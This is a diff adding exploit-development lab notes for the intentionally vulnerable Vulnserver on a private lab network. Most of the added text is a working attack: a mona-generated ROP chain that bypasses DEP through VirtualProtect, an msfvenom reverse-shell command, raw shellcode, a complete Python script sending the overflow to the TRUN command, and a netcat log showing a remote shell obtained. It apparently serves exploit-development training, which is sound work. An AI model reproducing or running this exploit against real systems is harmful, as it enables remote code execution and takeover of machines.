@@ -461,6 +461,176 @@ whoami
 desktop-pnacspn\user
 
 
+-- EXPLOIT DEVELOPER 2 --
+Turned on DEP -> JMP ESP not possible anymore
+
+Find modules without ASLR
+-> .dll file (see screenshot) 
+
+Generate rop chain with mona
+!mona rop -m *.dll -cp nonull 
+-> *** [ Python ] ***
+
+  def create_rop_chain():
+
+    # rop chain generated with mona.py - www.corelan.be
+    rop_gadgets = [
+      #[---INFO:gadgets_to_set_esi:---]
+      0x76d05991,  # POP EAX # RETN [msvcrt.dll] ** REBASED ** ASLR 
+      0x6250609c,  # ptr to &VirtualProtect() [IAT essfunc.dll]
+      0x776417e2,  # MOV EAX,DWORD PTR DS:[EAX] # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0x754f9b1a,  # XCHG EAX,ESI # RETN 0x00 [WS2_32.dll] ** REBASED ** ASLR 
+      #[---INFO:gadgets_to_set_ebp:---]
+      0x77655e41,  # POP EBP # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0x625011bb,  # & jmp esp [essfunc.dll]
+      #[---INFO:gadgets_to_set_ebx:---]
+      0x625011fc,  # POP EDX # RETN [essfunc.dll] 
+      0xfffffdff,  # Value to negate, will become 0x00000201
+      0x754fde23,  # NEG EDX # RETN [WS2_32.dll] ** REBASED ** ASLR 
+      0x775f2c69,  # MOV EBX,EDX # RETN [ntdll.dll] ** REBASED ** ASLR 
+      #[---INFO:gadgets_to_set_edx:---]
+      0x776513d8,  # POP EDX # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0xffffffc0,  # Value to negate, will become 0x00000040
+      0x754fde23,  # NEG EDX # RETN [WS2_32.dll] ** REBASED ** ASLR 
+      #[---INFO:gadgets_to_set_ecx:---]
+      0x776cd42f,  # POP ECX # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0x75ef3fc5,  # &Writable location [KERNELBASE.dll] ** REBASED ** ASLR
+      #[---INFO:gadgets_to_set_edi:---]
+      0x7764fc85,  # POP EDI # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0x75aef006,  # RETN (ROP NOP) [RPCRT4.dll] ** REBASED ** ASLR
+      #[---INFO:gadgets_to_set_eax:---]
+      0x75e0b587,  # POP EAX # RETN [KERNELBASE.dll] ** REBASED ** ASLR 
+      0x90909090,  # nop
+      #[---INFO:pushad:---]
+      0x75e82672,  # PUSHAD # RETN [KERNELBASE.dll] ** REBASED ** ASLR 
+    ]
+    return ''.join(struct.pack('<I', _) for _ in rop_gadgets)
+
+  rop_chain = create_rop_chain()
+
+Generate reverse shell payload
+-> msfvenom -p windows/shell_reverse_tcp LHOST=10.0.2.15 LPORT=4444 -b "\x00" -f python -v shellcode
+
+Make python script:
+
+import socket
+import struct
+
+target_ip = "10.0.2.3"
+target_port = 9999
+
+offset = 2004
+
+# Msfvenom shellcode
+shellcode =  b""
+shellcode += b"\xba\x66\xe0\x63\xe1\xd9\xeb\xd9\x74\x24\xf4"
+shellcode += b"\x58\x31\xc9\xb1\x52\x31\x50\x12\x83\xe8\xfc"
+shellcode += b"\x03\x36\xee\x81\x14\x4a\x06\xc7\xd7\xb2\xd7"
+shellcode += b"\xa8\x5e\x57\xe6\xe8\x05\x1c\x59\xd9\x4e\x70"
+shellcode += b"\x56\x92\x03\x60\xed\xd6\x8b\x87\x46\x5c\xea"
+shellcode += b"\xa6\x57\xcd\xce\xa9\xdb\x0c\x03\x09\xe5\xde"
+shellcode += b"\x56\x48\x22\x02\x9a\x18\xfb\x48\x09\x8c\x88"
+shellcode += b"\x05\x92\x27\xc2\x88\x92\xd4\x93\xab\xb3\x4b"
+shellcode += b"\xaf\xf5\x13\x6a\x7c\x8e\x1d\x74\x61\xab\xd4"
+shellcode += b"\x0f\x51\x47\xe7\xd9\xab\xa8\x44\x24\x04\x5b"
+shellcode += b"\x94\x61\xa3\x84\xe3\x9b\xd7\x39\xf4\x58\xa5"
+shellcode += b"\xe5\x71\x7a\x0d\x6d\x21\xa6\xaf\xa2\xb4\x2d"
+shellcode += b"\xa3\x0f\xb2\x69\xa0\x8e\x17\x02\xdc\x1b\x96"
+shellcode += b"\xc4\x54\x5f\xbd\xc0\x3d\x3b\xdc\x51\x98\xea"
+shellcode += b"\xe1\x81\x43\x52\x44\xca\x6e\x87\xf5\x91\xe6"
+shellcode += b"\x64\x34\x29\xf7\xe2\x4f\x5a\xc5\xad\xfb\xf4"
+shellcode += b"\x65\x25\x22\x03\x89\x1c\x92\x9b\x74\x9f\xe3"
+shellcode += b"\xb2\xb2\xcb\xb3\xac\x13\x74\x58\x2c\x9b\xa1"
+shellcode += b"\xcf\x7c\x33\x1a\xb0\x2c\xf3\xca\x58\x26\xfc"
+shellcode += b"\x35\x78\x49\xd6\x5d\x13\xb0\xb1\x6b\xe4\xb8"
+shellcode += b"\x4e\x04\xe6\xbc\x41\x88\x6f\x5a\x0b\x20\x26"
+shellcode += b"\xf5\xa4\xd9\x63\x8d\x55\x25\xbe\xe8\x56\xad"
+shellcode += b"\x4d\x0d\x18\x46\x3b\x1d\xcd\xa6\x76\x7f\x58"
+shellcode += b"\xb8\xac\x17\x06\x2b\x2b\xe7\x41\x50\xe4\xb0"
+shellcode += b"\x06\xa6\xfd\x54\xbb\x91\x57\x4a\x46\x47\x9f"
+shellcode += b"\xce\x9d\xb4\x1e\xcf\x50\x80\x04\xdf\xac\x09"
+shellcode += b"\x01\x8b\x60\x5c\xdf\x65\xc7\x36\x91\xdf\x91"
+shellcode += b"\xe5\x7b\xb7\x64\xc6\xbb\xc1\x68\x03\x4a\x2d"
+shellcode += b"\xd8\xfa\x0b\x52\xd5\x6a\x9c\x2b\x0b\x0b\x63"
+shellcode += b"\xe6\x8f\x06\xff\x97\x98\xf0\xa6\x32\xe5\x9c"
+shellcode += b"\x58\xe9\x2a\x99\xda\x1b\xd3\x5e\xc2\x6e\xd6"
+shellcode += b"\x1b\x44\x83\xaa\x34\x21\xa3\x19\x34\x60"
+
+
+def create_rop_chain():
+    # rop chain generated with mona.py - www.corelan.be
+    rop_gadgets = [
+      #[---INFO:gadgets_to_set_esi:---]
+      0x76d05991,  # POP EAX # RETN [msvcrt.dll] ** REBASED ** ASLR 
+      0x6250609c,  # ptr to &VirtualProtect() [IAT essfunc.dll]
+      0x776417e2,  # MOV EAX,DWORD PTR DS:[EAX] # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0x754f9b1a,  # XCHG EAX,ESI # RETN 0x00 [WS2_32.dll] ** REBASED ** ASLR 
+      #[---INFO:gadgets_to_set_ebp:---]
+      0x77655e41,  # POP EBP # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0x625011bb,  # & jmp esp [essfunc.dll]
+      #[---INFO:gadgets_to_set_ebx:---]
+      0x625011fc,  # POP EDX # RETN [essfunc.dll] 
+      0xfffffdff,  # Value to negate, will become 0x00000201
+      0x754fde23,  # NEG EDX # RETN [WS2_32.dll] ** REBASED ** ASLR 
+      0x775f2c69,  # MOV EBX,EDX # RETN [ntdll.dll] ** REBASED ** ASLR 
+      #[---INFO:gadgets_to_set_edx:---]
+      0x776513d8,  # POP EDX # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0xffffffc0,  # Value to negate, will become 0x00000040
+      0x754fde23,  # NEG EDX # RETN [WS2_32.dll] ** REBASED ** ASLR 
+      #[---INFO:gadgets_to_set_ecx:---]
+      0x776cd42f,  # POP ECX # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0x75ef3fc5,  # &Writable location [KERNELBASE.dll] ** REBASED ** ASLR
+      #[---INFO:gadgets_to_set_edi:---]
+      0x7764fc85,  # POP EDI # RETN [ntdll.dll] ** REBASED ** ASLR 
+      0x75aef006,  # RETN (ROP NOP) [RPCRT4.dll] ** REBASED ** ASLR
+      #[---INFO:gadgets_to_set_eax:---]
+      0x75e0b587,  # POP EAX # RETN [KERNELBASE.dll] ** REBASED ** ASLR 
+      0x90909090,  # nop
+      #[---INFO:pushad:---]
+      0x75e82672,  # PUSHAD # RETN [KERNELBASE.dll] ** REBASED ** ASLR 
+    ]
+    return b''.join(struct.pack('<I', _) for _ in rop_gadgets)
+
+rop_chain = create_rop_chain()
+
+prefix = b"A"*offset
+nopsled_len = 20
+nopsled = b"\x90"*nopsled_len
+padding_len = 3000 - offset - len(rop_chain) - nopsled_len - len(shellcode)
+padding = b"F"* padding_len
+
+buffer = prefix + rop_chain + nopsled + shellcode + padding
+
+payload = b"TRUN /.:/" + buffer
+
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((target_ip, target_port))
+s.recv(1024)
+s.send(payload)
+s.close()
+
+Listen on port 4444 and then execute script
+-> 
+┌──(kali㉿kali)-[~]
+└─$ python Desktop/rop.py
+
+┌──(kali㉿kali)-[~]
+└─$ nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [10.0.2.15] from (UNKNOWN) [10.0.2.3] 63430
+Microsoft Windows [Version 10.0.26100.1742]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Users\user\Desktop\vulnserver-master\vulnserver-master>whoami
+whoami
+desktop-pnacspn\user
+
+C:\Users\user\Desktop\vulnserver-master\vulnserver-master>
+
+
+
+
+
 
 
 
